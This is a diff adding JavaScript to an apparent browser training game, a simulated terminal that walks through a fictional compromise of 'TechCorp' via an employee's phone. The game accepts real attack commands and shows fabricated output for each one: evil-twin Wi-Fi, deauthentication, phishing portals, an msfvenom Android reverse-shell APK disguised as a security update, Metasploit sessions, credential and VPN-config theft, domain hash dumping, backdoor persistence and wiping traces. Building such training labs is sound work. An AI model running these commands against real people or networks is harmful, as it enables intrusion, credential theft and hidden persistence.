+            { command: "download /data/data/com.techcorp.vpn/files/config.ovpn /tmp/techcorp_vpn.ovpn", description: "Download VPN configuration", category: "mobile" },
+            
+            // Network Infiltration
+            { command: "openvpn --config /tmp/techcorp_vpn.ovpn --auth-user-pass /tmp/john_creds.txt", description: "Connect via stolen VPN", category: "network" },
+            { command: "nmap -sS -sV -O 10.0.0.0/16 --top-ports 1000", description: "Internal network discovery", category: "network" },
+            { command: "nslookup _ldap._tcp.dc._msdcs.techcorp.local", description: "Domain controller discovery", category: "network" },
+            { command: "smbclient -L //10.0.2.50 -U jmitchell%DevSecOps2024!", description: "SMB share enumeration", category: "network" },
+            { command: "python3 /opt/BloodHound.py/bloodhound.py -u jmitchell -p 'DevSecOps2024!' -d techcorp.local -ns 10.0.1.10 -c all", description: "Active Directory enumeration", category: "network" },
+            
+            // Data Exfiltration & Persistence
+            { command: "smbclient //10.0.2.50/Development -U jmitchell%DevSecOps2024! -c 'recurse ON; ls'", description: "Browse file shares", category: "exfiltration" },
+            { command: "smbget -R smb://10.0.2.50/Development/MobileApp/ -U jmitchell%DevSecOps2024!", description: "Download files via SMB", category: "exfiltration" },
+            { command: "schtasks /create /tn 'SystemUpdate' /tr 'powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File C:\\temp\\backdoor.ps1' /sc daily /st 09:00 /s 10.0.3.25 /u jmitchell /p DevSecOps2024!", description: "Create scheduled task persistence", category: "persistence" },
+            { command: "python3 /opt/impacket/examples/secretsdump.py techcorp.local/jmitchell:DevSecOps2024!@10.0.1.10", description: "Extract domain hashes", category: "persistence" },
+            { command: "airmon-ng stop wlan0mon && rm -rf /tmp/evil_twin* && history -c", description: "Clean up attack traces", category: "cleanup" }
+        ];
+
+        // Initialize game
+        function initGame() {
+            terminal = document.getElementById('terminal');
+            achievementToast = document.getElementById('achievement-toast');
+            toastTitle = document.getElementById('toast-title');
+            toastDesc = document.getElementById('toast-desc');
+            
+            // Initialize display
+            addTerminalOutput("=== Mobile Device Compromise Operations Center ===", "info");
+            addTerminalOutput("MISSION: Compromise TechCorp via employee mobile device", "warning");
+            addTerminalOutput("TARGET: John Mitchell (Senior Developer)", "warning");
+            addTerminalOutput("VECTOR: Coffee shop evil twin attack", "warning");
+            addTerminalOutput("Type 'help' for available commands", "info");
+            addTerminalOutput("", "cmd-output");
+            
+            // Create initial terminal line
+            const initialLine = document.createElement('div');
+            initialLine.className = 'terminal-line';
+            
+            const prompt = document.createElement('span');
+            prompt.className = 'terminal-prompt';
+            prompt.textContent = 'attacker@kali:~$ ';
+            
+            input = document.createElement('input');
+            input.className = 'terminal-input';
+            input.type = 'text';
+            
+            initialLine.appendChild(prompt);
+            initialLine.appendChild(input);
+            terminal.appendChild(initialLine);
+            
+            inputLine = initialLine;
+            
+            // Add event listener
+            input.addEventListener('keydown', handleInput);
+            input.focus();
+            
+            updateStats();
+            renderObjectives();
+            renderCommandReference();
+        }
+
+
+        // Handle terminal input
+        function handleInput(event) {
+            if (event.key === 'Enter') {
+                const command = input.value.trim();
+                
+                // Add command to terminal
+                const commandLine = document.createElement('pre');
+                commandLine.className = 'terminal-line';
+                commandLine.innerHTML = `<span class="terminal-prompt">attacker@kali:~$ </span><span class="cmd-output">${command}</span>`;
+                terminal.appendChild(commandLine);
+                
+                // Process command
+                processCommand(command);
+                
+                // Create new input line
+                const newInputLine = document.createElement('div');
+                newInputLine.className = 'terminal-line';
+                const newPrompt = document.createElement('span');
+                newPrompt.className = 'terminal-prompt';
+                newPrompt.textContent = 'attacker@kali:~$ ';
+                const newInput = document.createElement('input');
+                newInput.className = 'terminal-input';
+                newInput.type = 'text';
+                
+                newInputLine.appendChild(newPrompt);
+                newInputLine.appendChild(newInput);
+                terminal.appendChild(newInputLine);
+                
+                input = newInput;
+                inputLine = newInputLine;
+                input.addEventListener('keydown', handleInput);
+                input.focus();
+                
+                terminal.scrollTop = terminal.scrollHeight;
+            }
+        }
+
+        // Process terminal commands
+        function processCommand(command) {
+            gameState.totalAttempts++;
+            
+            // Handle game commands
+            if (command === 'help') {
+                showHelp();
+                return;
+            } else if (command === 'objectives') {
+                showObjectives();
+                return;
+            } else if (command === 'tools') {
+                showCommandReference();
+                return;
+            } else if (command === 'stats') {
+                showStats();
+                return;
+            } else if (command === 'clear') {
+                clearTerminal();
+                return;
+            } else if (command === 'hint') {
+                giveHint();
+                return;
+            }
+            
+            // Check if command matches current objective
+            const currentObjective = objectives.find(obj => obj.active);
+            if (currentObjective && command === currentObjective.requiredCommand) {
+                // Correct command
+                gameState.correctAttempts++;
+                gameState.xp += currentObjective.xpReward;
+                gameState.toolsUsed++;
+                
+                // Mark objective as completed
+                currentObjective.completed = true;
+                currentObjective.active = false;
+                
+                // Show command output
+                const cmdObj = mobileCommands.find(cmd => cmd.command === command);
+                if (cmdObj) {
+                    showCommandOutput(cmdObj);
+                }
+                
+                // Activate next objective
+                const nextObjective = objectives.find(obj => obj.id === currentObjective.id + 1);
+                if (nextObjective) {
+                    nextObjective.active = true;
+                    showAchievement("Phase Complete!", `${currentObjective.name} completed! +${currentObjective.xpReward} XP`);
+                } else {
+                    showAchievement("Mission Complete!", "Corporate network fully compromised!", "level-up");
+                    gameState.malwareAnalyzed++;
+                }
+                
+                checkLevelUp();
+                updateStats();
+                renderObjectives();
+                
+            } else {
+                // Check if it's a valid command but not the current objective
+                const validCommand = mobileCommands.find(cmd => cmd.command === command);
+                if (validCommand) {
+                    showCommandOutput(validCommand);
+                    addTerminalOutput("Command executed, but not the current objective.", "warning");
+                } else {
+                    addTerminalOutput(`Command '${command}' not found. Type 'help' for available commands.`, "error");
+                }
+            }
+        }
+
+        // Give hint for current objective
+        function giveHint() {
+            const currentObjective = objectives.find(obj => obj.active);
+            if (!currentObjective) {
+                addTerminalOutput("No active objective to provide hints for.", "warning");
+                return;
+            }
+            
+            if (currentObjective.hintsUsed >= currentObjective.hints.length) {
+                if (!currentObjective.answerRevealed) {
+                    addTerminalOutput(`ANSWER: ${currentObjective.requiredCommand}`, "info");
+                    currentObjective.answerRevealed = true;
+                    renderObjectives();
+                } else {
+                    addTerminalOutput("All hints used and answer already revealed.", "warning");
+                }
+                return;
+            }
+            
+            const hint = currentObjective.hints[currentObjective.hintsUsed];
+            addTerminalOutput(`HINT ${currentObjective.hintsUsed + 1}: ${hint}`, "info");
+            currentObjective.hintsUsed++;
+            gameState.hintsUsed++;
+            
+            renderObjectives();
+            
+            if (currentObjective.hintsUsed >= currentObjective.hints.length) {
+                addTerminalOutput("No more hints available. Type 'hint' again to reveal the answer.", "warning");
+            }
+        }
+
+        // Check if command is valid
+        function isValidCommand(command) {
+            const gameCommands = ['help', 'objectives', 'tools', 'stats', 'clear', 'hint'];
+            if (gameCommands.includes(command)) {
+                return true;
+            }
+            
+            return mobileCommands.some(cmd => cmd.command === command);
+        }
+
+        // Show simulated output for mobile attack commands
+        function showCommandOutput(cmdObj) {
+            let output = "";
+            
+            switch(cmdObj.command) {
+                case "theharvester -d techcorp.com -l 500 -b google,linkedin,twitter":
+                    output = "*******************************************************************\n" +
+"*  _   _                                            _             *\n" +
+"* | |_| |__   ___    /\\  /\\__ _ _ ____   _____  ___| |_ ___ _ __   *\n" +
+"* | __| '_ \\ / _ \\  / /_/ / _` | '__\\ \\ / / _ \\/ __| __/ _ \\ '__|  *\n" +
+"* | |_| | | |  __/ / __  / (_| | |   \\ V /  __/\\__ \\ ||  __/ |     *\n" +
+"*  \\__|_| |_|\\___| \\/ /_/ \\__,_|_|    \\_/ \\___||___/\\__\\___|_|     *\n" +
+"*                                                                 *\n" +
+"* theHarvester 4.4.3                                             *\n" +
+"*******************************************************************\n" +
+"\n" +
+"[*] Target: techcorp.com\n" +
+"[*] Searching Google...\n" +
+"[*] Searching LinkedIn...\n" +
+"[*] Searching Twitter...\n" +
+"\n" +
+"[*] Emails found:\n" +
+"==================\n" +
+"john.mitchell@techcorp.com\n" +
+"sarah.chen@techcorp.com\n" +
+"mike.rodriguez@techcorp.com\n" +
+"admin@techcorp.com\n" +
+"support@techcorp.com\n" +
+"\n" +
+"[*] LinkedIn profiles found:\n" +
+"============================\n" +
+"John Mitchell - Senior Software Developer at TechCorp\n" +
+"Sarah Chen - DevOps Engineer at TechCorp\n" +
+"Mike Rodriguez - Security Analyst at TechCorp\n" +
+"\n" +
+"[*] Twitter mentions:\n" +
+"====================\n" +
+"@john_mitchell_dev: \"Great coffee at Brew & Bytes this morning! #developer #coffee\"\n" +
+"@john_mitchell_dev: \"Daily routine: coffee at 8:30, code until lunch #techlife\"";
+                    addTerminalOutput("TARGET IDENTIFIED: John Mitchell found with coffee shop references!", "success");
+                    break;
+                    
+                case "sherlock john_mitchell_dev --timeout 10 --print-found":
+                    output = "Sherlock v0.14.3\n" +
+"https://github.com/sherlock-project/sherlock\n" +
+"\n" +
+"[*] Checking username john_mitchell_dev on:\n" +
+"\n" +
+"[+] Instagram: https://www.instagram.com/john_mitchell_dev\n" +
+"    - Bio: \"Senior Dev @TechCorp | Coffee enthusiast | Daily at Brew & Bytes 8:30am\"\n" +
+"    - Recent post: \"Perfect latte at my usual spot! ☕ #BrewAndBytes #MorningRitual\"\n" +
+"    - Location tagged: Brew & Bytes Coffee, 123 Tech Street\n" +
+"\n" +
+"[+] Twitter: https://twitter.com/john_mitchell_dev\n" +
+"    - Bio: \"Software Developer | Coffee addict | Check-ins at Brew & Bytes\"\n" +
+"    - Recent: \"8:30am coffee run complete! Ready to code 💻 #routine\"\n" +
+"\n" +
+"[+] LinkedIn: https://linkedin.com/in/johnmitchelldev\n" +
+"    - Position: Senior Software Developer at TechCorp Industries\n" +
+"    - Location: Downtown Tech District";
+                    addTerminalOutput("SOCIAL MEDIA INTEL: Daily 8:30 AM routine at Brew & Bytes Coffee confirmed!", "success");
+                    break;
+                    
+                case "airodump-ng wlan0mon --band abg --write coffee_survey":
+                    output = " CH  6 ][ Elapsed: 2 mins ][ 2024-12-23 08:15\n" +
+"\n" +
+" BSSID              PWR  Beacons    #Data, #/s  CH   MB   CC  ESSID\n" +
+"\n" +
+" 00:1A:2B:3C:4D:5E  -42       89        0    0   6   54e  WPA2 BrewBytes_Guest\n" +
+" 00:2B:3C:4D:5E:6F  -65       45        0    0  11   54e  WPA2 CoffeeShop_WiFi\n" +
+" 00:3C:4D:5E:6F:70  -78       23        0    0   1   54e  WPA2 Starbucks_WiFi\n" +
+" 00:4D:5E:6F:70:81  -55       67        0    0   6   54e  WPA3 TechCorp_Mobile\n" +
+"\n" +
+" BSSID              STATION            PWR   Rate    Lost    Frames  Notes  Probes\n" +
+"\n" +
+" 00:1A:2B:3C:4D:5E  A4:B5:C6:D7:E8:F9  -45    0 - 1e     0       12             Samsung Galaxy\n" +
+" 00:1A:2B:3C:4D:5E  B5:C6:D7:E8:F9:0A  -67    0 - 1      0        8             iPhone\n" +
+" 00:4D:5E:6F:70:81  A4:B5:C6:D7:E8:F9  -52    0 - 54e    0       45             TechCorp_Corporate";
+                    addTerminalOutput("WIFI SURVEY COMPLETE: Target AP 'BrewBytes_Guest' identified, John's device (A4:B5:C6:D7:E8:F9) detected!", "success");
+                    break;
+                    
+                case "airmon-ng start wlan0":
+                    output = "PHY\tInterface\tDriver\t\tChipset\n" +
+"\n" +
+"phy0\twlan0\t\trt2800usb\tRalink Technology, Corp. RT2870/RT3070\n" +
+"\n" +
+"\t\t(mac80211 monitor mode vif enabled for [phy0]wlan0 on [phy0]wlan0mon)\n" +
+"\t\t(mac80211 station mode vif disabled for [phy0]wlan0)\n" +
+"\n" +
+"Found 2 processes that could cause trouble.\n" +
+"Kill them using 'airmon-ng check kill' before putting\n" +
+"the card in monitor mode, they will interfere by changing channels\n" +
+"and sometimes putting the interface back in managed mode\n" +
+"\n" +
+"    PID Name\n" +
+"   1234 NetworkManager\n" +
+"   5678 wpa_supplicant\n" +
+"\n" +
+"Interface wlan0mon created successfully";
+                    addTerminalOutput("MONITOR MODE ENABLED: wlan0mon interface ready for evil twin attack!", "success");
+                    break;
+                    
+                case "hostapd /etc/hostapd/evil_twin.conf":
+                    output = "Configuration file: /etc/hostapd/evil_twin.conf\n" +
+"Using interface wlan1 with hwaddr 02:00:00:00:01:00 and ssid \"BrewBytes_Guest\"\n" +
+"wlan1: interface state UNINITIALIZED->ENABLED\n" +
+"wlan1: AP-ENABLED\n" +
+"wlan1: STA 00:00:00:00:00:00 IEEE 802.11: associated\n" +
+"wlan1: AP-STA-CONNECTED 00:00:00:00:00:00\n" +
+"\n" +
+"Evil Twin Configuration:\n" +
+"========================\n" +
+"SSID: BrewBytes_Guest\n" +
+"Channel: 6\n" +
+"Security: Open (for initial connection)\n" +
+"Gateway: 192.168.4.1\n" +
+"DHCP Range: 192.168.4.100-192.168.4.200\n" +
+"Captive Portal: ACTIVE\n" +
+"Signal Strength: -35 dBm (stronger than legitimate AP)";
+                    addTerminalOutput("EVIL TWIN DEPLOYED: Rogue AP 'BrewBytes_Guest' broadcasting with stronger signal!", "success");
+                    break;
+                    
+                case "python3 /opt/evilginx2/evilginx -p /opt/evilginx2/phishlets":
+                    output = "      ___       _ _       _       ___\n" +
+"     / _ \\_   _(_) |     (_)_ __ \\ \\ /\n" +
+"    / /_\\/ \\ / / | |     | | '_ \\ \\ V /\n" +
+"   / /_\\\\  V /| | |  _  | | | | | | |\n" +
+"   \\____/ \\_/ |_|_| (_) |_|_| |_| |_|\n" +
+"\n" +
+"                    by @kgretzky\n" +
+"\n" +
+"[08:25:14] [inf] Evilginx 3.2.0 masquerading as: BrewBytes Coffee Portal\n" +
+"[08:25:14] [inf] Loading phishlet: coffee-portal\n" +
+"[08:25:14] [inf] Setting up reverse proxy for: portal.brewbytes.com\n" +
+"[08:25:15] [inf] Captive portal active on: 192.168.4.1:80\n" +
+"[08:25:15] [inf] Phishing page cloned successfully\n" +
+"[08:25:15] [inf] Session hijacking enabled\n" +
+"[08:25:15] [inf] Credential harvesting active\n" +
+"\n" +
+"Portal Features:\n" +
+"================\n" +
+"- WiFi Terms & Conditions page\n" +
+"- Email registration requirement\n" +
+"- Social media login options\n" +
+"- Mobile app download prompt\n" +
+"- Security update notifications";
+                    addTerminalOutput("CAPTIVE PORTAL ACTIVE: Evilginx2 phishing portal ready to harvest credentials!", "success");
+                    break;
+                    
+                case "aireplay-ng --deauth 10 -a 00:1A:2B:3C:4D:5E -c A4:B5:C6:D7:E8:F9 wlan0mon":
+                    output = "08:28:45  Waiting for beacon frame (BSSID: 00:1A:2B:3C:4D:5E) on channel 6\n" +
+"08:28:45  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:46  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:47  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:48  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:49  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:50  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:51  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:52  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:53  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]\n" +
+"08:28:54  Sending 64 directed DeAuth (code 7). STMAC: [A4:B5:C6:D7:E8:F9] [0|0 ACKs]";
+                    addTerminalOutput("DEAUTH ATTACK SUCCESSFUL: John's device disconnected from legitimate AP!", "success");
+                    break;
+                    
+                case "tcpdump -i wlan0mon -w evil_twin_capture.pcap":
+                    output = "tcpdump: listening on wlan0mon, link-type IEEE802_11_RADIO (802.11 plus radiotap header), capture size 262144 bytes\n" +
+"08:29:15.123456 Beacon (BrewBytes_Guest) [1.0* 2.0* 5.5* 11.0* 6.0 9.0 12.0 18.0 Mbit] ESS CH: 6, PRIVACY\n" +
+"08:29:15.234567 Probe Request () [1.0* 2.0* 5.5* 11.0* 6.0 9.0 12.0 18.0 Mbit] A4:B5:C6:D7:E8:F9\n" +
+"08:29:15.345678 Probe Response (BrewBytes_Guest) [1.0* 2.0* 5.5* 11.0* 6.0 9.0 12.0 18.0 Mbit] CH: 6\n" +
+"08:29:15.456789 Authentication (Open System)-1: Successful A4:B5:C6:D7:E8:F9\n" +
+"08:29:15.567890 Assoc Request (BrewBytes_Guest) [1.0* 2.0* 5.5* 11.0* 6.0 9.0 12.0 18.0 Mbit] A4:B5:C6:D7:E8:F9\n" +
+"08:29:15.678901 Assoc Response AID(1) :: Successful A4:B5:C6:D7:E8:F9\n" +
+"08:29:16.123456 DHCP Request from A4:B5:C6:D7:E8:F9 for 192.168.4.101\n" +
+"08:29:16.234567 DHCP ACK to A4:B5:C6:D7:E8:F9 (192.168.4.101)\n" +
+"^C\n" +
+"8 packets captured\n" +
+"8 packets received by filter\n" +
+"0 packets dropped by kernel";
+                    addTerminalOutput("VICTIM CONNECTED: John's Samsung Galaxy S23 connected to evil twin AP (192.168.4.101)!", "success");
+                    break;
+                    
+                case "msfvenom -p android/meterpreter/reverse_tcp LHOST=192.168.4.1 LPORT=4444 -o malicious_update.apk":
+                    output = "[-] No platform was selected, choosing Msf::Module::Platform::Android from the payload\n" +
+"[-] No arch selected, selecting arch: dalvik from the payload\n" +
+"No encoder specified, outputting raw payload\n" +
+"Payload size: 10308 bytes\n" +
+"Final size of apk file: 894567 bytes\n" +
+"Saved as: malicious_update.apk\n" +
+"\n" +
+"APK Details:\n" +
+"============\n" +
+"Package: com.android.systemupdate\n" +
+"App Name: System Security Update\n" +
+"Version: 14.0.1\n" +
+"Permissions: INTERNET, ACCESS_NETWORK_STATE, WRITE_EXTERNAL_STORAGE\n" +
+"Target SDK: 34 (Android 14)\n" +
+"Payload: android/meterpreter/reverse_tcp\n" +
+"LHOST: 192.168.4.1\n" +
+"LPORT: 4444";
+                    addTerminalOutput("ANDROID PAYLOAD GENERATED: Malicious APK disguised as security update created!", "success");
+                    break;
+                    
+                case "msfconsole -x 'use exploit/multi/handler; set payload android/meterpreter/reverse_tcp; set LHOST 192.168.4.1; set LPORT 4444; exploit'":
+                    output = "       =[ metasploit v6.3.31-dev                          ]\n" +
+"+ -- --=[ 2328 exploits - 1218 auxiliary - 413 post       ]\n" +
+"+ -- --=[ 1385 payloads - 46 encoders - 11 nops           ]\n" +
+"+ -- --=[ 9 evasion                                        ]\n" +
+"\n" +
+"[*] Using configured payload android/meterpreter/reverse_tcp\n" +
+"payload => android/meterpreter/reverse_tcp\n" +
+"LHOST => 192.168.4.1\n" +
+"LPORT => 4444\n" +
+"[*] Started reverse TCP handler on 192.168.4.1:4444\n" +
+"[*] Sending stage (77048 bytes) to 192.168.4.101\n" +
+"[*] Meterpreter session 1 opened (192.168.4.1:4444 -> 192.168.4.101:35678) at 2024-12-23 08:32:15 +0000\n" +
+"\n" +
+"meterpreter >";
+                    addTerminalOutput("METERPRETER SESSION ESTABLISHED: Android device compromised successfully!", "success");
+                    break;
+                    
+                case "python3 /opt/social-engineer-toolkit/setoolkit":
+                    output = "         .--.                     .--.      .--.                     .--.\n" +
+"        /    \\                   /    \\    /    \\                   /    \\\n" +
+"       | .--. |                 | .--. |  | .--. |                 | .--. |\n" +
+"       | |  | |    .-------.    | |  | |  | |  | |    .-------.    | |  | |\n" +
+"       | '--' |   /         \\   | '--' |  | '--' |   /         \\   | '--' |\n" +
+"        \\    /   /   .-----. \\   \\    /    \\    /   /   .-----. \\   \\    /\n" +
+"         '--'   /   /       \\ \\   '--'      '--'   /   /       \\ \\   '--'\n" +
+"               /   /         \\ \\                  /   /         \\ \\\n" +
+"              /   /           \\ \\                /   /           \\ \\\n" +
+"             '---'             '---'            '---'             '---'\n" +
+"\n" +
+"[---]        The Social-Engineer Toolkit (SET)         [---]\n" +
+"[---]        Created by: David Kennedy (ReL1K)         [---]\n" +
+"[---]                Version: 8.0.3                    [---]\n" +
+"[---]              Codename: 'Maverick'                [---]\n" +
+"[---]        Follow us on Twitter: @TrustedSec         [---]\n" +
+"\n" +
+" Select from the menu:\n" +
+"\n" +
+"   1) Social-Engineering Attacks\n" +
+"   2) Penetration Testing (Fast-Track)\n" +
+"   3) Third Party Modules\n" +
+"   4) Update the Social-Engineer Toolkit\n" +
+"   5) Update SET configuration\n" +
+"   6) Help, Credits, and About\n" +
+"\n" +
+"  99) Exit the Social-Engineer Toolkit\n" +
+"\n" +
+"set> 1\n" +
+"set:webattack> 3\n" +
+"set:webattack:infectious> 2\n" +
+"\n" +
+"[*] Android APK payload delivery configured\n" +
+"[*] Captive portal integration enabled\n" +
+"[*] Social engineering template: Security Update\n" +
+"[*] Delivery method: Captive portal redirect";
+                    addTerminalOutput("SET CONFIGURED: Social engineering delivery system ready for APK deployment!", "success");
+                    break;
+                    
+                case "sessions -i 1":
+                    output = "[*] Starting interaction with 1...\n" +
+"\n" +
+"meterpreter > sysinfo\n" +
+"Computer    : localhost\n" +
+"OS          : Android 14 - API 34 (Samsung SM-G998B)\n" +
+"Architecture: aarch64\n" +
+"Meterpreter : dalvik/android\n" +
+"\n" +
+"meterpreter >";
+                    addTerminalOutput("ANDROID SESSION ACTIVE: Full access to John's Samsung Galaxy S23!", "success");
+                    break;
+                    
+                case "sysinfo":
+                    output = "Computer    : localhost\n" +
+"OS          : Android 14 - API 34 (Samsung SM-G998B)\n" +
+"Architecture: aarch64\n" +
+"Meterpreter : dalvik/android\n" +
+"Device      : Samsung Galaxy S23 (SM-G998B)\n" +
+"IMEI        : 351756061523456\n" +
+"Phone       : +1-555-0123\n" +
+"Carrier     : Verizon Wireless\n" +
+"Android ID  : 9774d56d682e549c\n" +
+"Build       : G998BXXU5EWKA\n" +
+"Kernel      : 5.10.198-android12-9-00005-gfb8f4f2b8c8e-ab9471867\n" +
+"Root        : No\n" +
+"SELinux     : Enforcing";
+                    addTerminalOutput("DEVICE PROFILED: Complete system information extracted from target device!", "success");
+                    break;
+                    
+                case "run post/android/gather/enum_applications":
+                    output = "[*] Enumerating installed applications...\n" +
+"\n" +
+"Package Name                          | App Name                    | Version\n" +
+"=====================================|=============================|=========\n" +
+"com.techcorp.vpn                     | TechCorp VPN               | 3.2.1\n" +
+"com.slack.android                    | Slack                      | 23.10.10\n" +
+"com.microsoft.teams                  | Microsoft Teams            | 1416/1.0.0.2023094101\n" +
+"com.google.android.apps.authenticator| Google Authenticator       | 7.0\n" +
+"com.lastpass.lpandroid               | LastPass                   | 4.109.0\n" +
+"com.android.chrome                   | Chrome                     | 119.0.6045.193\n" +
+"com.whatsapp                         | WhatsApp                   | 2.23.24.26\n" +
+"com.instagram.android                | Instagram                  | 305.0.0.37.119\n" +
+"com.twitter.android                  | X                          | 10.21.0-release.0\n" +
+"com.github.android                   | GitHub                     | 1.119.1\n" +
+"com.termux                           | Termux                     | 0.118.0\n" +
+"\n" +
+"[+] Found 47 total applications\n" +
+"[+] Corporate apps detected: TechCorp VPN, Slack, Teams\n" +
+"[+] Security apps detected: LastPass, Google Authenticator";
+                    addTerminalOutput("CORPORATE APPS DISCOVERED: TechCorp VPN and communication apps identified!", "success");
+                    break;
+                    
+                case "run post/android/gather/enum_wifi_profiles":
+                    output = "[*] Enumerating saved WiFi profiles...\n" +
+"\n" +
+"SSID                    | Security | Password/Key\n" +
+"========================|==========|================================\n" +
+"TechCorp_Corporate      | WPA3     | Tc0rp2024!Secure\n" +
+"BrewBytes_Guest         | Open     | (none)\n" +
+"John_Home_5G            | WPA2     | Mitchell2023!\n" +
+"Starbucks WiFi          | Open     | (none)\n" +
+"TechCorp_Guest          | WPA2     | Guest@2024\n" +
+"AndroidAP_8472          | WPA2     | hotspot123\n" +
+"\n" +
+"[+] Found 6 saved WiFi networks\n" +
+"[+] Corporate network credentials extracted!\n" +
+"[+] TechCorp_Corporate: Tc0rp2024!Secure";
+                    addTerminalOutput("WIFI CREDENTIALS HARVESTED: Corporate network password extracted!", "success");
+                    break;
+                    
+                case "download /data/data/com.techcorp.vpn/files/config.ovpn /tmp/techcorp_vpn.ovpn":
+                    output = "[*] Downloading /data/data/com.techcorp.vpn/files/config.ovpn...\n" +
+"[*] Downloaded 2.34 KiB of 2.34 KiB (100.0%): /data/data/com.techcorp.vpn/files/config.ovpn -> /tmp/techcorp_vpn.ovpn\n" +
+"[*] Download completed.\n" +
+"\n" +
+"VPN Configuration Preview:\n" +
+"==========================\n" +
+"client\n" +
+"dev tun\n" +
+"proto udp\n" +
+"remote vpn.techcorp.com 1194\n" +
+"resolv-retry infinite\n" +
+"nobind\n" +
+"auth-user-pass\n" +
+"cipher AES-256-CBC\n" +
+"auth SHA256\n" +
+"key-direction 1\n" +
+"comp-lzo\n" +
+"verb 3";
+                    addTerminalOutput("VPN CONFIG STOLEN: TechCorp OpenVPN configuration file extracted!", "success");
+                    break;
+                    
+                case "openvpn --config /tmp/techcorp_vpn.ovpn --auth-user-pass /tmp/john_creds.txt":
+                    output = "Mon Dec 23 08:45:12 2024 OpenVPN 2.5.9 x86_64-pc-linux-gnu [SSL (OpenSSL)] [LZO] [LZ4] [EPOLL] [PKCS11] [MH/PKTINFO] [AEAD] built on Sep 29 2023\n" +
+"Mon Dec 23 08:45:12 2024 library versions: OpenSSL 3.0.2 15 Mar 2022, LZO 2.10\n" +
+"Mon Dec 23 08:45:12 2024 TCP/UDP: Preserving recently used remote address: [AF_INET]vpn.techcorp.com:1194\n" +
+"Mon Dec 23 08:45:12 2024 Socket Buffers: R=[212992->212992] S=[212992->212992]\n" +
+"Mon Dec 23 08:45:12 2024 UDP link local: (not bound)\n" +
+"Mon Dec 23 08:45:12 2024 UDP link remote: [AF_INET]203.0.113.100:1194\n" +
+"Mon Dec 23 08:45:13 2024 TLS: Initial packet from [AF_INET]203.0.113.100:1194, sid=12345678 90abcdef\n" +
+"Mon Dec 23 08:45:14 2024 VERIFY OK: depth=1, CN=TechCorp-CA\n" +
+"Mon Dec 23 08:45:14 2024 VERIFY OK: depth=0, CN=vpn.techcorp.com\n" +
+"Mon Dec 23 08:45:15 2024 Control Channel: TLSv1.3, cipher TLSv1.3 TLS_AES_256_GCM_SHA384\n" +
+"Mon Dec 23 08:45:15 2024 [vpn.techcorp.com] Peer Connection Initiated with [AF_INET]203.0.113.100:1194\n" +
+"Mon Dec 23 08:45:16 2024 TUN/TAP device tun0 opened\n" +
+"Mon Dec 23 08:45:16 2024 net_route_v4_best_gw query: dst 0.0.0.0\n" +
+"Mon Dec 23 08:45:16 2024 /sbin/ip route add 10.0.0.0/8 via 10.8.0.1\n" +
+"Mon Dec 23 08:45:16 2024 Initialization Sequence Completed";
+                    addTerminalOutput("VPN CONNECTED: Successfully connected to TechCorp internal network (10.0.0.0/8)!", "success");
+                    break;
+                    
+                case "nmap -sS -sV -O 10.0.0.0/16 --top-ports 1000":
+                    output = "Starting Nmap 7.94 ( https://nmap.org ) at 2024-12-23 08:50 UTC\n" +
+"Nmap scan report for DC01.techcorp.local (10.0.1.10)\n" +
+"Host is up (0.001s latency).\n" +
+"PORT     STATE SERVICE       VERSION\n" +
+"53/tcp   open  domain        Microsoft DNS 6.1.7601 (1DB15D39) (Windows Server 2022)\n" +
+"88/tcp   open  kerberos-sec  Microsoft Windows Kerberos (server time: 2024-12-23 08:50:15Z)\n" +
+"135/tcp  open  msrpc         Microsoft Windows RPC\n" +
+"139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn\n" +
+"389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: techcorp.local0., Site: Default-First-Site-Name)\n" +
+"445/tcp  open  microsoft-ds  Windows Server 2022 Standard 21H2 microsoft-ds (workgroup: TECHCORP)\n" +
+"3389/tcp open  ms-wbt-server Microsoft Terminal Services\n" +
+"OS details: Microsoft Windows Server 2022\n" +
+"\n" +
+"Nmap scan report for FS01.techcorp.local (10.0.2.50)\n" +
+"Host is up (0.002s latency).\n" +
+"PORT     STATE SERVICE       VERSION\n" +
+"135/tcp  open  msrpc         Microsoft Windows RPC\n" +
+"139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn\n" +
+"445/tcp  open  microsoft-ds  Windows Server 2019 Standard microsoft-ds\n" +
+"3389/tcp open  ms-wbt-server Microsoft Terminal Services\n" +
+"\n" +
+"Nmap scan report for WS-JMITCHELL (10.0.3.25)\n" +
+"Host is up (0.003s latency).\n" +
+"PORT     STATE SERVICE       VERSION\n" +
+"135/tcp  open  msrpc         Microsoft Windows RPC\n" +
+"139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn\n" +
+"445/tcp  open  microsoft-ds  Windows 11 Pro microsoft-ds\n" +
+"3389/tcp open  ms-wbt-server Microsoft Terminal Services";
+                    addTerminalOutput("INTERNAL NETWORK MAPPED: Domain controller, file server, and workstations discovered!", "success");
+                    break;
+                    
+                case "nslookup _ldap._tcp.dc._msdcs.techcorp.local":
+                    output = "Server:\t\t10.0.1.10\n" +
+"Address:\t10.0.1.10#53\n" +
+"\n" +
+"_ldap._tcp.dc._msdcs.techcorp.local\tservice = 0 100 389 DC01.techcorp.local.\n" +
+"\n" +
+"Name:\tDC01.techcorp.local\n" +
+"Address: 10.0.1.10\n" +
+"\n" +
+"Additional Information:\n" +
+"======================\n" +
+"Domain Controller: DC01.techcorp.local\n" +
+"IP Address: 10.0.1.10\n" +
+"LDAP Port: 389\n" +
